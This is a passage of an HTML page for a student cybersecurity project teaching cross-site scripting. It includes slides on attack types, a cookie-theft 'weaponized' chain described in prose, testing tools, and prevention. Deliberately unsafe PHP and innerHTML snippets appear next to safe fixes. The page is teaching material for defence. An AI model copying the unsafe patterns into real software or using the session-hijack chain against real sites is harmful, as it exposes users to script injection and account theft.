@@ -1,0 +1,1541 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>XSS Demonstration Project - Team 13</title>
+  <!-- Google Fonts -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;600&family=Outfit:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+  <!-- FontAwesome Icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+  <!-- Floating Simulated Toast Alerts -->
+  <div id="toast-container"></div>
+
+  <!-- Custom Browser Popup Simulator (Since real alert blocks UI execution) -->
+  <div id="simulated-alert" class="modal-overlay hidden">
+    <div class="simulated-alert-box">
+      <div class="alert-header">
+        <span class="alert-dot red"></span>
+        <span class="alert-dot yellow"></span>
+        <span class="alert-dot green"></span>
+        <span class="alert-title"><i class="fa-solid fa-triangle-exclamation"></i> JavaScript Alert</span>
+      </div>
+      <div class="alert-body">
+        <p id="alert-message">XSS Executed successfully!</p>
+        <div class="alert-meta">
+          <strong>Domain Context:</strong> <code id="alert-origin">sandbox.local</code><br>
+          <strong>Access Token / Cookie:</strong> <code id="alert-cookie">session_id=None</code>
+        </div>
+      </div>
+      <div class="alert-footer">
+        <button id="alert-close-btn" class="btn btn-primary">Dismiss</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- App Header -->
+  <header class="app-header">
+    <div class="header-logo">
+      <div class="logo-shield">
+        <i class="fa-solid fa-shield-halved"></i>
+      </div>
+      <div class="logo-text">
+        <span class="brand-title">XSS<span class="accent">.LABS</span></span>
+        <span class="brand-subtitle">Project Team #13</span>
+      </div>
+    </div>
+    <nav class="app-nav">
+      <button class="nav-tab active" data-tab="slides-tab">
+        <i class="fa-solid fa-desktop"></i> Slide Deck
+      </button>
+      <button class="nav-tab" data-tab="labs-tab">
+        <i class="fa-solid fa-flask"></i> Vulnerability Labs
+      </button>
+      <button class="nav-tab" data-tab="report-tab">
+        <i class="fa-solid fa-file-invoice"></i> Report Generator
+      </button>
+    </nav>
+    <div class="header-meta">
+      <span class="badge badge-cyber"><i class="fa-solid fa-circle-dot"></i> Sandbox Active</span>
+    </div>
+  </header>
+
+  <main class="app-container">
+
+    <!-- TAB 1: PRESENTATION SLIDES -->
+    <section id="slides-tab" class="tab-panel active">
+      <div class="slide-deck-container">
+        <!-- Slides Viewport -->
+        <div class="slide-viewport">
+          
+          <!-- Slide 1: Cover -->
+          <div class="slide-card active" data-slide="1">
+            <div class="slide-content cover-slide">
+              <div class="cyber-grid-bg"></div>
+              <div class="slide-header-badge">Project Team #13 Presentation</div>
+              <h1 class="main-title">Cross-Site<br><span class="gradient-text">Scripting</span></h1>
+              <p class="subtitle">When trusted browsers execute untrusted code</p>
+              <div class="tag-line">
+                <span>Reflected</span> &bull; <span>Stored</span> &bull; <span>DOM-Based</span> &bull; <span>Weaponized</span>
+              </div>
+              <div class="slide-divider"></div>
+              <div class="author-credits">
+                <h3>XSS attack vectors, lab demo walkthroughs, security impact, testing, and prevention</h3>
+                <p>Cyber Security Lab Project &bull; IIT Jodhpur</p>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 2: Team Members -->
+          <div class="slide-card" data-slide="2">
+            <div class="slide-content">
+              <h2>Project Team #13</h2>
+              <div class="accent-line"></div>
+              <p class="slide-desc">Cross-Site Scripting (XSS) Demonstration Project Members</p>
+              <div class="team-grid">
+                <div class="team-card">
+                  <div class="member-index">01</div>
+                  <div class="member-name">Ankit Purohit</div>
+                  <div class="member-roll">G25AIT2011</div>
+                </div>
+                <div class="team-card">
+                  <div class="member-index">02</div>
+                  <div class="member-name">Manoj Godara</div>
+                  <div class="member-roll">G25AIT2060</div>
+                </div>
+                <div class="team-card">
+                  <div class="member-index">03</div>
+                  <div class="member-name">Akash Deep</div>
+                  <div class="member-roll">G25AIT2006</div>
+                </div>
+                <div class="team-card">
+                  <div class="member-index">04</div>
+                  <div class="member-name">Aalekh Rai</div>
+                  <div class="member-roll">G25AIT2002</div>
+                </div>
+                <div class="team-card">
+                  <div class="member-index">05</div>
+                  <div class="member-name">Md Umar Sharief</div>
+                  <div class="member-roll">G25AIT2065</div>
+                </div>
+                <div class="team-card">
+                  <div class="member-index">06</div>
+                  <div class="member-name">Anu Kumar</div>
+                  <div class="member-roll">G25AIT2016</div>
+                </div>
+                <div class="team-card">
+                  <div class="member-index">07</div>
+                  <div class="member-name">Vikrant Rathor</div>
+                  <div class="member-roll">G25AIT2124</div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 3: Agenda -->
+          <div class="slide-card" data-slide="3">
+            <div class="slide-content">
+              <h2>Agenda</h2>
+              <div class="accent-line"></div>
+              <p class="slide-desc">Roadmap for the XSS project presentation</p>
+              
+              <div class="agenda-container">
+                <div class="agenda-item">
+                  <div class="agenda-num">01</div>
+                  <div class="agenda-details">
+                    <h4>Introduction</h4>
+                    <p>What XSS is and why it matters</p>
+                  </div>
+                </div>
+                <div class="agenda-item">
+                  <div class="agenda-num">02</div>
+                  <div class="agenda-details">
+                    <h4>Attack Vectors</h4>
+                    <p>Reflected, Stored, DOM-Based, Weaponized</p>
+                  </div>
+                </div>
+                <div class="agenda-item">
+                  <div class="agenda-num">03</div>
+                  <div class="agenda-details">
+                    <h4>Demo Walkthroughs</h4>
+                    <p>How each lab scenario is demonstrated</p>
+                  </div>
+                </div>
+                <div class="agenda-item">
+                  <div class="agenda-num">04</div>
+                  <div class="agenda-details">
+                    <h4>Security Impact</h4>
+                    <p>Sessions, phishing, data risks and trust</p>
+                  </div>
+                </div>
+                <div class="agenda-item">
+                  <div class="agenda-num">05</div>
+                  <div class="agenda-details">
+                    <h4>Testing Approach</h4>
+                    <p>Entry points, output review and safe validation</p>
+                  </div>
+                </div>
+                <div class="agenda-item">
+                  <div class="agenda-num">06</div>
+                  <div class="agenda-details">
+                    <h4>Prevention</h4>
+                    <p>Secure coding, CSP, cookies, tools and standards</p>
+                  </div>
+                </div>
+                <div class="agenda-item full-width">
+                  <div class="agenda-num">07</div>
+                  <div class="agenda-details">
+                    <h4>Conclusion</h4>
+                    <p>Key takeaways and final wrapping messages</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 4: What is XSS? -->
+          <div class="slide-card" data-slide="4">
+            <div class="slide-content">
+              <h2>1. What is Cross-Site Scripting?</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">Client-side code injection inside a trusted web application</p>
+              
+              <div class="split-layout">
+                <div class="info-block card-dark text-left">
+                  <h3><i class="fa-solid fa-code text-cyan"></i> Definition</h3>
+                  <p>XSS occurs when an application accepts user-controlled input and places it into a page without safe handling. The browser treats the injected content as part of the trusted site and may execute it as script.</p>
+                  
+                  <h3 class="mt-20"><i class="fa-solid fa-circle-exclamation text-rose"></i> Core Issue</h3>
+                  <p>Untrusted input becomes executable browser content. The weakness is usually missing output encoding, unsafe DOM updates, or overly trusted rich-text input.</p>
+                </div>
+                <div class="info-block card-dark text-left border-rose">
+                  <h3><i class="fa-solid fa-user-secret text-rose"></i> What an Attacker May Do:</h3>
+                  <ul class="styled-list">
+                    <li><i class="fa-solid fa-key"></i> <strong>Hijack sessions</strong> where cookies are exposed without security flags.</li>
+                    <li><i class="fa-solid fa-mask"></i> <strong>Redirect users</strong> to phishing or fake authentication portals.</li>
+                    <li><i class="fa-solid fa-edit"></i> <strong>Modify page content</strong> or spoof dynamic payment forms.</li>
+                    <li><i class="fa-solid fa-user-check"></i> <strong>Perform requests</strong> (CSRF-like actions) on behalf of the victim.</li>
+                    <li><i class="fa-solid fa-database"></i> <strong>Capture sensitive details</strong> keystroke logging or forms data.</li>
+                  </ul>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 5: Why XSS Matters -->
+          <div class="slide-card" data-slide="5">
+            <div class="slide-content">
+              <h2>2. Why XSS Matters</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">A small browser-side bug can become a serious business risk</p>
+              
+              <div class="grid-columns-3">
+                <div class="card-dark accent-bottom border-blue">
+                  <span class="icon-bubble bg-blue"><i class="fa-solid fa-wallet"></i></span>
+                  <h4>Payment & Personal Data</h4>
+                  <p>Past incidents show script injection can lead to unauthorized exposure of payment details, profile records, or authentication material.</p>
+                </div>
+                <div class="card-dark accent-bottom border-yellow">
+                  <span class="icon-bubble bg-yellow"><i class="fa-solid fa-share-nodes"></i></span>
+                  <h4>Fast Spread</h4>
+                  <p>A stored payload or a crafted social link can compromise numerous users quickly because the script runs automatically in their trusted browser context.</p>
+                </div>
+                <div class="card-dark accent-bottom border-rose">
+                  <span class="icon-bubble bg-rose"><i class="fa-solid fa-eye-slash"></i></span>
+                  <h4>Hard to Detect</h4>
+                  <p>DOM-based XSS may execute fully inside client scripts. It might never touch the server side, leaving server logs clean and legacy scanners blind.</p>
+                </div>
+              </div>
+              <div class="takeaway-banner mt-30">
+                <i class="fa-solid fa-quote-left text-cyan"></i>
+                <strong>Takeaway:</strong> XSS is not just a harmless alert box. It impacts session identity, organizational trust, data integrity, and ultimate user safety.
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 6: Main XSS Attack Vectors -->
+          <div class="slide-card" data-slide="6">
+            <div class="slide-content">
+              <h2>3. Main XSS Attack Vectors</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">The project demonstrates four practical categories</p>
+              
+              <div class="vectors-grid">
+                <div class="vector-card">
+                  <div class="vector-header">
+                    <span class="v-num">01</span>
+                    <h3>Reflected XSS</h3>
+                  </div>
+                  <p>The payload is echoed immediately back inside the HTTP response. It usually requires enticing a target to click a custom malicious hyperlink.</p>
+                  <div class="v-pill border-blue text-blue">Volatile &bull; Link-Driven</div>
+                </div>
+                <div class="vector-card">
+                  <div class="vector-header">
+                    <span class="v-num">02</span>
+                    <h3>Stored XSS</h3>
+                  </div>
+                  <p>The payload is persisted inside a database or configuration file. It executes automatically for every subsequent user viewing the compromised records.</p>
+                  <div class="v-pill border-rose text-rose">Persistent &bull; High Impact</div>
+                </div>
+                <div class="vector-card">
+                  <div class="vector-header">
+                    <span class="v-num">03</span>
+                    <h3>DOM-Based XSS</h3>
+                  </div>
+                  <p>The vulnerability exists fully in client side scripts. Client JS reads source data (e.g. `location.hash`) and writes it unsafely to a DOM sink.</p>
+                  <div class="v-pill border-yellow text-yellow">Client-Side &bull; Hard to Scan</div>
+                </div>
+                <div class="vector-card">
+                  <div class="vector-header">
+                    <span class="v-num">04</span>
+                    <h3>Weaponized XSS</h3>
+                  </div>
+                  <p>Chains script injection to demonstrate realistic threat scenario: harvesting session cookie variables and transmitting them to mock adversary infrastructure.</p>
+                  <div class="v-pill border-emerald text-emerald">Chained &bull; Realistic Scenario</div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 7: Reflected XSS Demo -->
+          <div class="slide-card" data-slide="7">
+            <div class="slide-content">
+              <h2>4. Reflected XSS Demo</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">Malicious input is reflected back in the immediate response</p>
+              
+              <div class="split-layout">
+                <div class="steps-flow text-left">
+                  <h3>The Attack Flow:</h3>
+                  <div class="flow-step">
+                    <div class="step-circle">1</div>
+                    <div>
+                      <strong>Input enters URL:</strong> Attacker crafts a link containing code parameters.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">2</div>
+                    <div>
+                      <strong>Server reflects value:</strong> Server echo is delivered into HTML without sanitization.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">3</div>
+                    <div>
+                      <strong>Browser renders page:</strong> The DOM engine receives script syntax blocks.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">4</div>
+                    <div>
+                      <strong>Script executes:</strong> Victim session triggers custom code commands.
+                    </div>
+                  </div>
+                </div>
+                <div class="card-dark text-left">
+                  <h3><i class="fa-solid fa-magnifying-glass text-cyan"></i> Lab Objective</h3>
+                  <p>Explore search queries loaded straight to the document body. Discover how injecting unescaped tags triggers code actions.</p>
+                  
+                  <h3 class="mt-20"><i class="fa-solid fa-screwdriver-wrench text-emerald"></i> Prevention Strategy</h3>
+                  <p>Utilize robust context-aware output encoding on any query parameters before inserting values directly inside HTML contexts.</p>
+                  <button class="btn btn-sm btn-accent mt-20 jump-to-lab" data-lab="reflected">Launch Reflected Lab <i class="fa-solid fa-arrow-right"></i></button>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 8: Stored XSS Demo -->
+          <div class="slide-card" data-slide="8">
+            <div class="slide-content">
+              <h2>5. Stored XSS Demo</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">Malicious input is saved and shown again to other users</p>
+              
+              <div class="split-layout">
+                <div class="steps-flow text-left">
+                  <h3>The Attack Flow:</h3>
+                  <div class="flow-step">
+                    <div class="step-circle">1</div>
+                    <div>
+                      <strong>Submit Input:</strong> Attacker posts a comment with injection codes.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">2</div>
+                    <div>
+                      <strong>Database Stores Payload:</strong> Application writes raw unescaped input to storage.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">3</div>
+                    <div>
+                      <strong>Victim visits page:</strong> Another viewer requests the comment wall.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">4</div>
+                    <div>
+                      <strong>Payload fires:</strong> Script triggers inside victim's session context automatically.
+                    </div>
+                  </div>
+                </div>
+                <div class="card-dark text-left">
+                  <h3><i class="fa-solid fa-message text-cyan"></i> Lab Objective</h3>
+                  <p>Inject scripting blocks into persistent comment logs. Watch how reloads and secondary visitors activate the script automatically.</p>
+                  
+                  <h3 class="mt-20"><i class="fa-solid fa-screwdriver-wrench text-emerald"></i> Prevention Strategy</h3>
+                  <p>Apply sanitization systems on rich-text input and implement HTML Entity Encoding at the output visualization layer.</p>
+                  <button class="btn btn-sm btn-accent mt-20 jump-to-lab" data-lab="stored">Launch Stored Lab <i class="fa-solid fa-arrow-right"></i></button>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 9: DOM-Based XSS Demo -->
+          <div class="slide-card" data-slide="9">
+            <div class="slide-content">
+              <h2>6. DOM-Based XSS Demo</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">The vulnerable logic exists inside client-side JavaScript</p>
+              
+              <div class="split-layout">
+                <div class="steps-flow text-left">
+                  <h3>The Attack Flow:</h3>
+                  <div class="flow-step">
+                    <div class="step-circle">1</div>
+                    <div>
+                      <strong>URL controls data:</strong> Values placed in hash tags or query fragments.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">2</div>
+                    <div>
+                      <strong>JS reads location:</strong> Client script retrieves values via source fields.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">3</div>
+                    <div>
+                      <strong>DOM updated unsafely:</strong> Client script feeds values directly to sinks.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">4</div>
+                    <div>
+                      <strong>Browser executes:</strong> Code execution runs completely on client client-side.
+                    </div>
+                  </div>
+                </div>
+                <div class="card-dark text-left">
+                  <h3><i class="fa-solid fa-code-fork text-cyan"></i> Lab Objective</h3>
+                  <p>Manipulate browser hash strings directly. Observe client-side JavaScript reading input and writing straight to the target layout.</p>
+                  
+                  <h3 class="mt-20"><i class="fa-solid fa-screwdriver-wrench text-emerald"></i> Prevention Strategy</h3>
+                  <p>Use safe sinks. Avoid `innerHTML`, `document.write()`, and `eval()`. Use `textContent` or framework auto-escaping libraries.</p>
+                  <button class="btn btn-sm btn-accent mt-20 jump-to-lab" data-lab="dom">Launch DOM Lab <i class="fa-solid fa-arrow-right"></i></button>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 10: Weaponized XSS Demo -->
+          <div class="slide-card" data-slide="10">
+            <div class="slide-content">
+              <h2>7. Weaponized XSS Demo</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">A safe lab-only demonstration of realistic XSS impact</p>
+              
+              <div class="split-layout">
+                <div class="steps-flow text-left">
+                  <h3>Chaining for Impact:</h3>
+                  <div class="flow-step">
+                    <div class="step-circle">1</div>
+                    <div>
+                      <strong>Establish C2 Hook:</strong> Monitor incoming stolen session data credentials.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">2</div>
+                    <div>
+                      <strong>Inject Theft Script:</strong> Store cookie capturing scripts in high-traffic portals.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">3</div>
+                    <div>
+                      <strong>Capture Session Keys:</strong> Exfiltrate authentication cookie values silently.
+                    </div>
+                  </div>
+                  <div class="flow-step">
+                    <div class="step-circle">4</div>
+                    <div>
+                      <strong>Hijack Credentials:</strong> Re-inject cookies to access the secure administrative area.
+                    </div>
+                  </div>
+                </div>
+                <div class="card-dark text-left">
+                  <h3><i class="fa-solid fa-skull-crossbones text-rose"></i> Lab Objective</h3>
+                  <p>Simulate a secure administrator bot. Inject scripts that extract browser session storage variables and hijack administrative portals completely.</p>
+                  
+                  <h3 class="mt-20"><i class="fa-solid fa-shield text-emerald"></i> Defense Architecture</h3>
+                  <p>Configure cookies with `HttpOnly` and `SameSite` flags. Implement a robust Content Security Policy (CSP) blocking inline script execution.</p>
+                  <button class="btn btn-sm btn-accent mt-20 jump-to-lab" data-lab="weaponized">Launch Weaponized Lab <i class="fa-solid fa-arrow-right"></i></button>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 11: End-to-End Attack Flow -->
+          <div class="slide-card" data-slide="11">
+            <div class="slide-content">
+              <h2>8. End-to-End Attack Flow</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">How the vulnerable application turns input into execution</p>
+              
+              <div class="e2e-diagram">
+                <div class="e2e-node border-blue">
+                  <div class="node-icon bg-blue"><i class="fa-solid fa-keyboard"></i></div>
+                  <h5>Entry Point</h5>
+                  <p>Form input, URL query, comment, or client variable</p>
+                </div>
+                <div class="e2e-arrow"><i class="fa-solid fa-chevron-right"></i></div>
+                
+                <div class="e2e-node border-rose">
+                  <div class="node-icon bg-rose"><i class="fa-solid fa-triangle-exclamation"></i></div>
+                  <h5>Unsafe Handling</h5>
+                  <p>No output encoding, dynamic concatenation, or unsafe DOM APIs</p>
+                </div>
+                <div class="e2e-arrow"><i class="fa-solid fa-chevron-right"></i></div>
+                
+                <div class="e2e-node border-yellow">
+                  <div class="node-icon bg-yellow"><i class="fa-solid fa-pager"></i></div>
+                  <h5>Trusted Page</h5>
+                  <p>Server output feeds raw input directly into the page source</p>
+                </div>
+                <div class="e2e-arrow"><i class="fa-solid fa-chevron-right"></i></div>
+                
+                <div class="e2e-node border-cyan">
+                  <div class="node-icon bg-cyan"><i class="fa-solid fa-network-wired"></i></div>
+                  <h5>Victim Browser</h5>
+                  <p>Browser rendering engine interprets inputs as scripts</p>
+                </div>
+                <div class="e2e-arrow"><i class="fa-solid fa-chevron-right"></i></div>
+                
+                <div class="e2e-node border-emerald">
+                  <div class="node-icon bg-emerald"><i class="fa-solid fa-skull"></i></div>
+                  <h5>Execution Impact</h5>
+                  <p>Session hijacking, page defacement, and credentials theft</p>
+                </div>
+              </div>
+              
+              <div class="takeaway-banner mt-30">
+                <strong>Project Focus:</strong> Highlight the unsafe code paths, demonstrate the resulting exploits, and implement secure coding defense structures to lock down these entry paths.
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 12: Testing Approach -->
+          <div class="slide-card" data-slide="12">
+            <div class="slide-content">
+              <h2>9. Testing Approach</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">A practical checklist for finding XSS in the demo application</p>
+              
+              <div class="testing-grid">
+                <div class="testing-item card-dark border-blue text-left">
+                  <h3><span class="num-marker bg-blue">1</span> Identify Inputs</h3>
+                  <p>Scan for input coordinates: search filters, comments, edit profiles, hash tokens, URL parameters, header cookies, and secondary API feeds.</p>
+                </div>
+                <div class="testing-item card-dark border-yellow text-left">
+                  <h3><span class="num-marker bg-yellow">2</span> Test Safely</h3>
+                  <p>Inject harmless marker tags (e.g. `&lt;xss&gt;` or `xss123`) first. Confirm if the string gets echoed into the DOM tree before running executable scripting tags.</p>
+                </div>
+                <div class="testing-item card-dark border-cyan text-left">
+                  <h3><span class="num-marker bg-cyan">3</span> Observe Output</h3>
+                  <p>Audit page sources, inspect target elements in browser devtools, review JavaScript error console boards, and monitor outbound network calls.</p>
+                </div>
+                <div class="testing-item card-dark border-rose text-left">
+                  <h3><span class="num-marker bg-rose">4</span> Scanner Scans</h3>
+                  <p>Integrate robust dynamic security scanners (DAST) such as OWASP ZAP, Burp Suite Professional, XSStrike, or Dalfox within CI pipelines.</p>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 13: XSS Prevention -->
+          <div class="slide-card" data-slide="13">
+            <div class="slide-content">
+              <h2>10. XSS Prevention - Defense in Depth</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">No single control is enough; combine multiple protections</p>
+              
+              <div class="grid-columns-3 text-left">
+                <div class="card-dark border-cyan">
+                  <h4><i class="fa-solid fa-code text-cyan"></i> Contextual Encoding</h4>
+                  <p>Encode user data before rendering: convert HTML tags into safe code entities (e.g., `&lt;` becomes `&amp;lt;`).</p>
+                </div>
+                <div class="card-dark border-emerald">
+                  <h4><i class="fa-solid fa-shield-halved text-emerald"></i> Safe APIs</h4>
+                  <p>Utilize client properties like `textContent` and `innerText` that write pure text. Keep `innerHTML` completely disabled.</p>
+                </div>
+                <div class="card-dark border-blue">
+                  <h4><i class="fa-solid fa-cookie text-blue"></i> HttpOnly Cookie Flag</h4>
+                  <p>Ensure session cookies use the `HttpOnly` attribute, completely blocking client-side JavaScript APIs from reading them.</p>
+                </div>
+                <div class="card-dark border-yellow">
+                  <h4><i class="fa-solid fa-lock text-yellow"></i> Content Security Policy</h4>
+                  <p>Set modern HTTP header directives (`Content-Security-Policy`) to disable inline scripts and limit script execution sources.</p>
+                </div>
+                <div class="card-dark border-rose">
+                  <h4><i class="fa-solid fa-filter text-rose"></i> Input Validation</h4>
+                  <p>Sanitize entries against allowed characters and strictly whitelist length limits, format shapes, and data types.</p>
+                </div>
+                <div class="card-dark border-purple">
+                  <h4><i class="fa-solid fa-magnifying-glass text-purple"></i> Security Audits</h4>
+                  <p>Run regular Static Application Security Testing (SAST) and manual security code reviews inside the development lifecycle.</p>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 14: Secure Coding Patterns -->
+          <div class="slide-card" data-slide="14">
+            <div class="slide-content">
+              <h2>11. Secure Coding Patterns</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">Simple changes that remove the vulnerable behavior</p>
+              
+              <div class="split-layout">
+                <div class="card-dark border-rose text-left">
+                  <h3 class="text-rose"><i class="fa-solid fa-triangle-exclamation"></i> Unsafe Patterns</h3>
+                  <div class="code-compare-container">
+                    <div class="code-header">Dynamic HTML Echoing (Backend)</div>
+                    <pre><code>// UNSAFE: Echoing raw user parameter
+echo "&lt;div&gt;Result: " . $_GET['q'] . "&lt;/div&gt;";</code></pre>
+                  </div>
+                  <div class="code-compare-container mt-10">
+                    <div class="code-header">Client-Side Location Bindings (DOM)</div>
+                    <pre><code>// UNSAFE: innerHTML with raw URL hash
+elem.innerHTML = location.hash;</code></pre>
+                  </div>
+                </div>
+                
+                <div class="card-dark border-emerald text-left">
+                  <h3 class="text-emerald"><i class="fa-solid fa-circle-check"></i> Safe Patterns</h3>
+                  <div class="code-compare-container">
+                    <div class="code-header">Contextual HTML Encoding (Backend)</div>
+                    <pre><code>// SAFE: Encode entities before print
+echo "&lt;div&gt;Result: " . htmlspecialchars($_GET['q'], ENT_QUOTES, 'UTF-8') . "&lt;/div&gt;";</code></pre>
+                  </div>
+                  <div class="code-compare-container mt-10">
+                    <div class="code-header">Text-Only DOM Binding (Client)</div>
+                    <pre><code>// SAFE: textContent ignores script parsing
+elem.textContent = location.hash;</code></pre>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 15: Tools & Standards -->
+          <div class="slide-card" data-slide="15">
+            <div class="slide-content">
+              <h2>12. Tools & Standards</h2>
+              <div class="accent-line"></div>
+              <p class="slide-sub">Useful references for testing and prevention</p>
+              
+              <div class="split-layout text-left">
+                <div class="card-dark">
+                  <h3><i class="fa-solid fa-book-bookmark text-cyan"></i> Standards & Guidelines</h3>
+                  <ul class="styled-list">
+                    <li><strong>OWASP Top 10:</strong> XSS is grouped within the Injection category and remains a core security test point.</li>
+                    <li><strong>OWASP XSS Prevention Cheat Sheet:</strong> Essential context-aware rules and escape functions.</li>
+                    <li><strong>OWASP DOM XSS Prevention Cheat Sheet:</strong> Secure programming techniques for client-side JavaScript.</li>
+                  </ul>
+                </div>
+                <div class="card-dark">
+                  <h3><i class="fa-solid fa-toolbox text-yellow"></i> Testing Toolbox</h3>
+                  <ul class="styled-list">
+                    <li><strong>OWASP ZAP / Burp Suite:</strong> Standard security proxies for manual interception and vulnerability scans.</li>
+                    <li><strong>Dalfox & XSStrike:</strong> Powerful command-line automation tools specializing in XSS scanning.</li>
+                    <li><strong>Browser DevTools:</strong> Excellent for reviewing DOM tree elements and searching for JavaScript errors.</li>
+                  </ul>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Slide 16: Conclusion -->
+          <div class="slide-card" data-slide="16">
+            <div class="slide-content cover-slide">
+              <div class="cyber-grid-bg"></div>
+              <h2>Conclusion</h2>
+              <div class="slide-divider"></div>
+              <div class="conclusion-cards">
+                <div class="c-card">
+                  <div class="c-card-icon"><i class="fa-solid fa-ban-smoke"></i></div>
+                  <p>XSS is a browser-side injection issue caused by unsafe handling of user input.</p>
+                </div>
+                <div class="c-card">
+                  <div class="c-card-icon"><i class="fa-solid fa-arrows-split-up-and-left"></i></div>
+                  <p>Reflected, Stored and DOM-Based XSS differ by where the payload lives and how it is triggered.</p>
+                </div>
+                <div class="c-card">
+                  <div class="c-card-icon"><i class="fa-solid fa-lock"></i></div>
+                  <p>The real risk is session abuse, phishing, data exposure and loss of user trust.</p>
+                </div>
+                <div class="c-card">
+                  <div class="c-card-icon"><i class="fa-solid fa-shield-halved"></i></div>
+                  <p>Strong prevention requires output encoding, validation, CSP, secure cookies and safe DOM APIs.</p>
+                </div>
+              </div>
+              <h1 class="gradient-text mt-30">Thank You!</h1>
+              <p class="subtitle">Questions & Discussion</p>
+            </div>
+          </div>
+
+        </div>
+
+        <!-- Slide Controls -->
+        <div class="slide-controls">
+          <button class="btn btn-secondary" id="prev-slide-btn"><i class="fa-solid fa-chevron-left"></i> Previous</button>
+          <span class="slide-progress-indicator"><span id="current-slide-num">1</span> / 16</span>
+          <button class="btn btn-secondary" id="next-slide-btn">Next <i class="fa-solid fa-chevron-right"></i></button>
+        </div>
+      </div>
+    </section>
+
+
+    <!-- TAB 2: VULNERABILITY LABS -->
+    <section id="labs-tab" class="tab-panel">
+      <div class="labs-workspace">
+        
+        <!-- LAB NAVIGATION & ATTACK PATH GRAPH -->
+        <aside class="labs-sidebar">
+          <h3>Interactive Labs</h3>
+          <div class="lab-nav-buttons">
+            <button class="lab-selector active" data-lab="reflected">
+              <span class="lab-badge badge-blue">Lab 01</span>
+              <span class="lab-title">Reflected XSS</span>
+            </button>
+            <button class="lab-selector" data-lab="stored">
+              <span class="lab-badge badge-rose">Lab 02</span>
+              <span class="lab-title">Stored XSS</span>
+            </button>
+            <button class="lab-selector" data-lab="dom">
+              <span class="lab-badge badge-yellow">Lab 03</span>
+              <span class="lab-title">DOM-Based XSS</span>
+            </button>
+            <button class="lab-selector" data-lab="weaponized">
+              <span class="lab-badge badge-emerald">Lab 04</span>
+              <span class="lab-title">Weaponized Session Hijack</span>
+            </button>
+          </div>
+
+          <!-- Attack Flow Visualizer panel -->
+          <div class="attack-flow-card">
+            <h4><i class="fa-solid fa-network-wired"></i> Live Attack Vector Flow</h4>
+            <div class="flow-visual-steps">
+              <div class="visual-step active" id="visual-step-1">
+                <span class="flow-icon"><i class="fa-solid fa-keyboard"></i></span>
+                <span class="flow-label">1. Entry Point</span>
+              </div>
+              <div class="visual-arrow"><i class="fa-solid fa-down-long"></i></div>
+              <div class="visual-step" id="visual-step-2">
+                <span class="flow-icon"><i class="fa-solid fa-triangle-exclamation"></i></span>
+                <span class="flow-label">2. Unsafe Render</span>
+              </div>
+              <div class="visual-arrow"><i class="fa-solid fa-down-long"></i></div>
+              <div class="visual-step" id="visual-step-3">
+                <span class="flow-icon"><i class="fa-solid fa-code"></i></span>
+                <span class="flow-label">3. Execution</span>
+              </div>
+            </div>
+            <div class="flow-status-text">
+              Status: <span id="flow-status" class="text-yellow">Awaiting Input...</span>
+            </div>
+          </div>
+        </aside>
+
+        <!-- LAB VIEWPORT WORKSPACE -->
+        <main class="labs-main-viewport">
+          
+          <!-- Virtual Browser Frame -->
+          <div class="mock-browser">
+            <div class="browser-chrome">
+              <div class="chrome-buttons">
+                <span class="chrome-dot close"></span>
+                <span class="chrome-dot minimize"></span>
+                <span class="chrome-dot maximize"></span>
+              </div>
+              <div class="chrome-nav-arrows">
+                <i class="fa-solid fa-arrow-left disabled"></i>
+                <i class="fa-solid fa-arrow-right disabled"></i>
+                <i class="fa-solid fa-rotate-left" id="mock-refresh"></i>
+              </div>
+              <div class="chrome-address-bar">
